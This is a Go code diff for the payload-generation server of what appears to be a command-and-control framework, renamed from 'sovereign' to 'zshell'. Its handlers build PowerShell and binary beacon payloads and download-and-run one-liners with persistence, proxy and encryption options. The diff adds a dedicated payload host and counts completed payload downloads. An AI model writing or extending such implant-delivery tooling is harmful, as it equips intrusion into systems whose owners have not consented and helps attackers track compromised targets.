@@ -12,9 +12,9 @@ import (
 	"time"
 
 	"github.com/gin-gonic/gin"
-	"github.com/r0si/sovereign/internal/obfuscation"
-	"github.com/r0si/sovereign/internal/payload"
-	"github.com/r0si/sovereign/internal/util"
+	"github.com/r0si/zshell/internal/obfuscation"
+	"github.com/r0si/zshell/internal/payload"
+	"github.com/r0si/zshell/internal/util"
 )
 
 // sha256OfFile returns the hex SHA-256 and size of the hosted payload so
@@ -39,7 +39,6 @@ func (s *Server) handleGeneratePS1(c *gin.Context) {
 		Persist       bool   `form:"persist"`
 		SkipTLSVerify bool   `form:"skip_tls_verify"`
 		Filename      string `form:"filename"`
-		Profile       string `form:"profile"`
 		ListenerID    uint   `form:"listener_id"`
 		Proxy         string `form:"proxy"`
 		CryptoKey     string `form:"crypto_key"`
@@ -101,7 +100,6 @@ func (s *Server) handleGeneratePS1(c *gin.Context) {
 		SkipTLSVerify:   form.SkipTLSVerify,
 		Filename:        form.Filename,
 		Debug:           false,
-		Profile:         form.Profile,
 		ListenerID:      form.ListenerID,
 		Proxy:           form.Proxy,
 		CryptoKey:       form.CryptoKey,
@@ -148,7 +146,6 @@ func (s *Server) handleGenerateOneLiner(c *gin.Context) {
 		UserAgent       string `form:"user_agent"`
 		Persist         bool   `form:"persist"`
 		SkipTLSVerify   bool   `form:"skip_tls_verify"`
-		Profile         string `form:"profile"`
 		ListenerID      uint   `form:"listener_id"`
 		PayloadType     string `form:"payload_type"` // "exe", "ps1", "linux"
 		Proxy           string `form:"proxy"`
@@ -267,9 +264,8 @@ func (s *Server) handleGenerateOneLiner(c *gin.Context) {
 		UserAgent:     form.UserAgent,
 		Persist:       form.Persist,
 		SkipTLSVerify: form.SkipTLSVerify,
-		Filename:      "sovereign_beacon",
+		Filename:      "zshell_beacon",
 		Debug:         false,
-		Profile:       form.Profile,
 		ListenerID:    form.ListenerID,
 		P2PMode:       p2pMode,
 		P2PParent:     p2pParent,
@@ -391,6 +387,13 @@ func (s *Server) handleGenerateOneLiner(c *gin.Context) {
 	// payload was written.
 	baseURL := fmt.Sprintf("%s://%s", scheme, requestHost)
 	payloadURL := fmt.Sprintf("%s/payloads/%s/%s", baseURL, payloadID, filename)
+	// Prefer the dedicated read-only payload host when it is running: the URL
+	// then carries no console port, no API path and no session credential.
+	hostedViaPayloadHost := false
+	if dedicated, ok := s.payloadHostURL(payloadID, filename); ok {
+		payloadURL = dedicated
+		hostedViaPayloadHost = true
+	}
 
 	// Generate one-liner variants (verified variants carry the SHA-256 so the
 	// target validates the payload after download/resume, before executing).
@@ -416,6 +419,7 @@ func (s *Server) handleGenerateOneLiner(c *gin.Context) {
 		"payload_id":   payloadID,
 		"filename":     filename,
 		"download_url": payloadURL,
+		"payload_host": hostedViaPayloadHost,
 		"sha256":       payloadSHA,
 		"size":         payloadSize,
 		"expires_at":   time.Now().Add(HostedPayloadTTL).UTC().Format(time.RFC3339),
@@ -446,4 +450,11 @@ func (s *Server) handleServePayload(c *gin.Context) {
 		return
 	}
 	serveFileSafe(c, payloadPath, allowedDir, filename)
+	// Delivery instrumentation: only a GET that actually completed with the
+	// bytes counts as a download. A ranged/resumed fetch answers 206 and is
+	// still a download; HEAD and 404/traversal refusals are not.
+	st := c.Writer.Status()
+	if c.Request.Method == http.MethodGet && (st == http.StatusOK || st == http.StatusPartialContent) {
+		s.recordPanelPayloadDownload(c, payloadID, filename)
+	}
 }
